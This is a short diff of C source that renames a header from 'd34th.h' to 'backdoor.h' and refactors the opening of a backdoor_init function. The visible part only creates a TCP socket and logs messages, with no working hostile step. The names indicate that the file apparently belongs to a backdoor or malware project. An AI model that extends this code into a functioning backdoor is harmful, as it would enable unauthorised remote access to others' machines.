@@ -1,4 +1,6 @@
-#include "d34th.h"
+#include "backdoor.h"
+
+#include "log.h"
 
 #include <arpa/inet.h>
 #include <sys/socket.h> // AF_INET, SOCK_STREAM, send(), socket()
@@ -8,12 +10,9 @@
 
 int backdoor_init(t_backdoor *ctx)
 {
-	int sockfd;
-	struct sockaddr_in server;
-
 	LOG("[*] Creating TCP socket\n");
 
-	sockfd = socket(AF_INET, SOCK_STREAM, 0);
+	int sockfd = socket(AF_INET, SOCK_STREAM, 0);
 	if (sockfd < 0) {
 		LOG("[!] Failed to create TCP socket\n");
 		return (1);
